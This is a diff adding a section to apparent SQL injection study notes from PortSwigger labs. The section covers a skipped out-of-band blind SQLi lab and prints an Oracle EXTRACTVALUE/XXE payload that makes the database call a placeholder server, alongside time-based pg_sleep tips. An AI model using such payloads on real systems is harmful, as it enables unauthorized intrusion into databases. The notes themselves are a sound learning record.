@@ -265,3 +265,17 @@ SQL Injection is a vulnerability where an attacker can interfere with the querie
 
 **Key Takeaway:**
 *   Time-based Blind SQLi is heavily dependent on network conditions. If `pg_sleep(10)` causes confusion, `pg_sleep(5)` can be used. Always use `SingleThread` (concurrent=1) for accurate timing.
+
+
+## 🧪 Lab 16: Blind SQL injection with out-of-band interaction (Practitioner Level) - [Skipped]
+**Concept:** Triggering an out-of-band (OAST) network interaction (DNS/HTTP) when the application is entirely blind.
+
+**Why Skipped?**
+*   This lab requires an external server to receive the DNS/HTTP request. 
+*   The free version of Burp Suite (Community Edition) does not include Burp Collaborator, and PortSwigger's firewall blocks interactions to arbitrary third-party servers (like webhook.site or personal IPs). 
+*   Solution requires Burp Collaborator's default public server (Pro version).
+
+**Learning Points (OAST):**
+*   OAST is used when a vulnerability is entirely blind and time-delays are not possible.
+*   Payload used: `TrackingId=xyz'||(SELECT EXTRACTVALUE(xmltype('<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM "http://YOUR-SERVER"> %remote;]>'),'/l'))||'`
+*   The `EXTRACTVALUE` and `xmltype` functions force the Oracle database to make an external HTTP request to the specified server.
